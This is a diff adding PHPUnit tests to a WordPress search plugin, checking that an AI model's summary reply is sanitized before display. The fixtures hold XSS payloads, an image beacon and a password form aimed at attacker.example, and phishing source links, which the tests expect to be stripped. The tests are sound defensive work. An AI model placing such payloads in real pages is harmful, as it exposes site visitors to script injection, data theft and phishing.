@@ -23,6 +23,13 @@ class TestAISearchSummary extends \ElasticPressLabsTest\BaseTestCase {
 	protected $search_vectors = false;
 
 	/**
+	 * What the model replies in the test.
+	 *
+	 * @var string
+	 */
+	protected $reply = '{"response":"<p>Answer</p>"}';
+
+	/**
 	 * Setup each test.
 	 */
 	public function set_up() {
@@ -60,7 +67,7 @@ class TestAISearchSummary extends \ElasticPressLabsTest\BaseTestCase {
 	public function get_reply( $response, $search_term, $search_vectors ) {
 		$this->search_vectors = $search_vectors;
 
-		return '{"response":"<p>Answer</p>"}';
+		return $this->reply;
 	}
 
 	/**
@@ -138,5 +145,182 @@ class TestAISearchSummary extends \ElasticPressLabsTest\BaseTestCase {
 
 		$this->assertSame( 400, $too_long->get_status() );
 		$this->assertSame( 200, $accepted->get_status() );
+	}
+
+	/**
+	 * Request a summary with a reply of the model.
+	 *
+	 * @param string $reply What the model replies.
+	 * @return array `class` and `html`.
+	 */
+	protected function get_summary( string $reply ): array {
+		$this->reply = $reply;
+
+		return $this->request( [ 'search_query' => 'test' ] )->get_data();
+	}
+
+	/**
+	 * A reply that is not the expected JSON is never sent to the browser.
+	 *
+	 * @dataProvider unexpected_replies
+	 * @group ai-search-summary
+	 * @param string $reply What the model replies.
+	 */
+	public function test_reply_in_another_format_is_not_displayed( string $reply ) {
+		$summary = $this->get_summary( $reply );
+
+		$this->assertSame( 'ep-ai-search-summary-unformatted-response', $summary['class'] );
+		$this->assertStringNotContainsString( '<', $summary['html'] );
+		$this->assertStringNotContainsString( 'onerror', $summary['html'] );
+	}
+
+	/**
+	 * Replies that are not the expected JSON.
+	 *
+	 * @return array[]
+	 */
+	public function unexpected_replies(): array {
+		return [
+			'text with markup' => [ 'Sure! <img src=x onerror="alert(1)">' ],
+			'another key'      => [ '{"answer":"<img src=x onerror=alert(1)>"}' ],
+			'response as list' => [ '{"response":["<img src=x onerror=alert(1)>"]}' ],
+			'a JSON string'    => [ '"<img src=x onerror=alert(1)>"' ],
+		];
+	}
+
+	/**
+	 * A reply wrapped in a Markdown code fence is read, and sanitized like any other.
+	 *
+	 * @group ai-search-summary
+	 */
+	public function test_reply_in_a_code_fence_is_read() {
+		$summary = $this->get_summary( "```json\n{\"response\":\"<p>Fine <img src=x onerror=alert(1)></p>\"}\n```" );
+
+		$this->assertSame( 'ep-ai-search-summary-success', $summary['class'] );
+		$this->assertSame( '<p>Fine </p>', $summary['html'] );
+	}
+
+	/**
+	 * Only formatting tags and links to this site are kept.
+	 *
+	 * @group ai-search-summary
+	 */
+	public function test_reply_html_is_reduced_to_formatting() {
+		$response = '<div class="epio-response" onclick="alert(1)"><strong>Hi</strong>'
+			. '<img src="https://attacker.example/p.gif?d=leak">'
+			. '<script>alert(1)</script><style>p{}</style>'
+			. '<form action="https://attacker.example"><input name="pwd"></form>'
+			. '<iframe srcdoc="x"></iframe>'
+			. '<a href="https://attacker.example/login">Log in</a>'
+			. '<a href="//attacker.example/login">Log in again</a>'
+			. '<a href="javascript:alert(1)">Click</a>'
+			. '<a href="' . home_url( '/about/' ) . '">About</a>'
+			. '<a href="/contact/">Contact</a></div>';
+
+		$summary = $this->get_summary( wp_json_encode( [ 'response' => $response ] ) );
+
+		$expected = '<div class="epio-response"><strong>Hi</strong>'
+			. '<a >Log in</a><a >Log in again</a><a >Click</a>'
+			. '<a href="' . home_url( '/about/' ) . '">About</a>'
+			. '<a href="/contact/">Contact</a></div>';
+
+		$this->assertSame( 'ep-ai-search-summary-success', $summary['class'] );
+		$this->assertSame( $expected, $summary['html'] );
+	}
+
+	/**
+	 * The filters change the tags and the links that are kept.
+	 *
+	 * @group ai-search-summary
+	 */
+	public function test_allowed_html_and_links_are_filterable() {
+		$allow_images = function ( $allowed_html ) {
+			$allowed_html['img'] = [ 'src' => true ];
+			return $allowed_html;
+		};
+		$allow_docs   = function ( $allowed, $url ) {
+			return $allowed || 0 === strpos( $url, 'https://docs.example.org/' );
+		};
+
+		add_filter( 'ep_ai_search_summary_allowed_html', $allow_images );
+		add_filter( 'ep_ai_search_summary_is_link_allowed', $allow_docs, 10, 2 );
+
+		$response = '<img src="https://cdn.example.org/a.png"><a href="https://docs.example.org/a">Docs</a><a href="https://attacker.example/">No</a>';
+		$summary  = $this->get_summary( wp_json_encode( [ 'response' => $response ] ) );
+
+		remove_filter( 'ep_ai_search_summary_allowed_html', $allow_images );
+		remove_filter( 'ep_ai_search_summary_is_link_allowed', $allow_docs, 10 );
+
+		$this->assertSame( '<img src="https://cdn.example.org/a.png"><a href="https://docs.example.org/a">Docs</a><a >No</a>', $summary['html'] );
+	}
+
+	/**
+	 * Only posts of this site that anyone can view are listed as sources, with their own title.
+	 *
+	 * @group ai-search-summary
+	 */
+	public function test_references_are_limited_to_viewable_posts() {
+		$public   = self::factory()->post->create( [ 'post_title' => 'Real <em>title</em>' ] );
+		$draft    = self::factory()->post->create( [ 'post_status' => 'draft' ] );
+		$password = self::factory()->post->create( [ 'post_password' => 'secret' ] );
+
+		$reply = [
+			'response'   => '<p>Answer</p>',
+			'references' => [
+				[
+					'url'   => 'https://attacker.example/phish',
+					'title' => 'Official source',
+				],
+				[
+					'url'   => get_permalink( $public ),
+					'title' => 'A title the model made up',
+				],
+				[
+					'url'   => get_permalink( $public ),
+					'title' => 'The same post again',
+				],
+				[
+					'url'   => add_query_arg( 'p', $draft, home_url( '/' ) ),
+					'title' => 'Draft',
+				],
+				[
+					'url'   => get_permalink( $password ),
+					'title' => 'Protected',
+				],
+				[ 'title' => 'No URL' ],
+				'not an array',
+			],
+		];
+
+		$summary = $this->get_summary( wp_json_encode( $reply ) );
+
+		$expected = '<p>Answer</p><div class="ep-ai-search-summary--references"><p>Sources:</p><ul>'
+			. '<li><a href="' . esc_url( get_permalink( $public ) ) . '" target="_blank" rel="noopener noreferrer">Real title</a></li>'
+			. '</ul></div>';
+
+		$this->assertSame( $expected, $summary['html'] );
+	}
+
+	/**
+	 * No sources block when none of the references is kept.
+	 *
+	 * @group ai-search-summary
+	 */
+	public function test_no_references_block_without_valid_references() {
+		$reply = [
+			'response'   => '<p>Answer</p>',
+			'references' => [
+				[
+					'url'   => 'https://attacker.example/phish',
+					'title' => 'Official source',
+				],
+			],
+		];
+
+		$this->assertSame( '<p>Answer</p>', $this->get_summary( wp_json_encode( $reply ) )['html'] );
+
+		$reply['references'] = 'none';
+
+		$this->assertSame( '<p>Answer</p>', $this->get_summary( wp_json_encode( $reply ) )['html'] );
 	}
 }
